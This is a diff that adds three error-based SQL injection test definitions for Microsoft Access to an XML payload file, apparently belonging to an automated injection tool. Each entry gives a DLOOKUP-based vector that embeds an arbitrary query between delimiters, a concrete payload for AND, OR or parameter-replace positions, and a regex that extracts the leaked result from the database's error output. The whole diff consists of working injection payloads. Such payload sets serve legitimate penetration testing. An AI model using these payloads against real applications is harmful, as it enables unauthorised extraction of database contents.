@@ -1094,6 +1094,46 @@
     </test>
 
     <test>
+        <title>Microsoft Access AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (DLOOKUP)</title>
+        <stype>2</stype>
+        <level>2</level>
+        <risk>1</risk>
+        <clause>1,2,3,9</clause>
+        <where>1</where>
+        <!-- DLOOKUP (Access-exclusive) is parsing its first argument as an expression: reflects it if being malformed, while neither table has to exist -->
+        <vector>AND [RANDNUM]=DLOOKUP('[RANDNUM] [DELIMITER_START]'&amp;([QUERY])&amp;'[DELIMITER_STOP]','[RANDSTR]')</vector>
+        <request>
+            <payload>AND [RANDNUM]=DLOOKUP('[RANDNUM] [DELIMITER_START]'&amp;(IIF([RANDNUM]=[RANDNUM],1,0))&amp;'[DELIMITER_STOP]','[RANDSTR]')</payload>
+        </request>
+        <response>
+            <grep>[DELIMITER_START](?P&lt;result&gt;.*?)[DELIMITER_STOP]</grep>
+        </response>
+        <details>
+            <dbms>Microsoft Access</dbms>
+        </details>
+    </test>
+
+    <test>
+        <title>Microsoft Access OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (DLOOKUP)</title>
+        <stype>2</stype>
+        <level>4</level>
+        <risk>3</risk>
+        <clause>1,2,3,9</clause>
+        <where>1</where>
+        <!-- DLOOKUP (Access-exclusive) is parsing its first argument as an expression: reflects it if being malformed, while neither table has to exist -->
+        <vector>OR [RANDNUM]=DLOOKUP('[RANDNUM] [DELIMITER_START]'&amp;([QUERY])&amp;'[DELIMITER_STOP]','[RANDSTR]')</vector>
+        <request>
+            <payload>OR [RANDNUM]=DLOOKUP('[RANDNUM] [DELIMITER_START]'&amp;(IIF([RANDNUM]=[RANDNUM],1,0))&amp;'[DELIMITER_STOP]','[RANDSTR]')</payload>
+        </request>
+        <response>
+            <grep>[DELIMITER_START](?P&lt;result&gt;.*?)[DELIMITER_STOP]</grep>
+        </response>
+        <details>
+            <dbms>Microsoft Access</dbms>
+        </details>
+    </test>
+
+    <test>
         <title>H2 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)</title>
         <stype>2</stype>
         <level>1</level>
@@ -1543,6 +1583,26 @@
         </response>
         <details>
             <dbms>Firebird</dbms>
+        </details>
+    </test>
+
+    <test>
+        <title>Microsoft Access error-based - Parameter replace (DLOOKUP)</title>
+        <stype>2</stype>
+        <level>4</level>
+        <risk>1</risk>
+        <clause>1,3</clause>
+        <where>3</where>
+        <!-- DLOOKUP (Access-exclusive) is parsing its first argument as an expression: reflects it if being malformed, while neither table has to exist -->
+        <vector>DLOOKUP('[RANDNUM] [DELIMITER_START]'&amp;([QUERY])&amp;'[DELIMITER_STOP]','[RANDSTR]')</vector>
+        <request>
+            <payload>DLOOKUP('[RANDNUM] [DELIMITER_START]'&amp;(IIF([RANDNUM]=[RANDNUM],1,0))&amp;'[DELIMITER_STOP]','[RANDSTR]')</payload>
+        </request>
+        <response>
+            <grep>[DELIMITER_START](?P&lt;result&gt;.*?)[DELIMITER_STOP]</grep>
+        </response>
+        <details>
+            <dbms>Microsoft Access</dbms>
         </details>
     </test>
 
